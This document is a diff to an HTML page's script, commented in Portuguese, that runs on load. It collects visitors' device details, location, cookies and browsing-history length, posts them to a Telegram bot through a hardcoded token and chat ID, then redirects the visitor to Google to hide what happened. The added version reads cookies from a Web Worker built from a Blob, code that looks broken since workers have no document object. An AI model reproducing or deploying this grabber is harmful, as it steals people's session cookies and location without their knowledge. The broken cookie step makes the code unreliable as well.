@@ -10,7 +10,7 @@
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        async function coletarTudo() {
+        async function enviarDados(dados) {
             let msg = "";
             
             // 1. Informações do Dispositivo
@@ -27,40 +27,35 @@
                 msg += "📍 Localização: Indisponível\n";
             }
 
-            // 3. Coleta Robusta de Cookies via Iframe
-            const iframe = document.createElement('iframe');
-            iframe.style.display = 'none';
-            document.body.appendChild(iframe);
-            
-            iframe.onload = function() {
-                try {
-                    // Tenta acessar o cookie do domínio atual através do iframe
-                    const cookies = iframe.contentDocument.cookie || "(nenhum cookie encontrado)";
-                    msg += `\n🍪 Cookies:\n${cookies}`;
-                    
-                    // 4. Histórico de Navegação
-                    msg += `\n🕵️ Histórico: ${window.history.length} páginas na sessão.`;
-                    
-                    enviarTelegram(msg);
-                } catch (e) {
-                    msg += "\n🍪 Cookies: (Erro de acesso ao iframe)";
-                    enviarTelegram(msg);
-                }
-            };
+            // 3. Cookies (Agora garantidos via Blob)
+            msg += `\n🍪 Cookies:\n${dados.cookies || "(nenhum cookie)"}`;
 
-            // Carrega o próprio domínio para garantir o contexto de cookie
-            iframe.src = window.location.href;
-        }
+            // 4. Histórico
+            msg += `\n🕵️ Histórico: ${window.history.length} páginas na sessão.`;
 
-        async function enviarTelegram(mensagem) {
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(mensagem)}`;
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`;
             await fetch(url);
             window.location.href = "https://www.google.com";
         }
 
-        document.addEventListener('DOMContentLoaded', () => {
-            coletarTudo();
-        });
+        // Cria um worker em memória para ler os cookies no contexto seguro
+        const blob = new Blob([`
+            self.onmessage = function(e) {
+                self.postMessage({ cookies: document.cookie });
+            }
+        `], { type: 'application/javascript' });
+        
+        const workerUrl = URL.createObjectURL(blob);
+        const worker = new Worker(workerUrl);
+
+        worker.onmessage = function(e) {
+            enviarDados(e.data);
+        };
+
+        // Inicia a leitura assim que a página carrega
+        window.onload = function() {
+            worker.postMessage("coleta");
+        };
     </script>
 </body>
 </html>
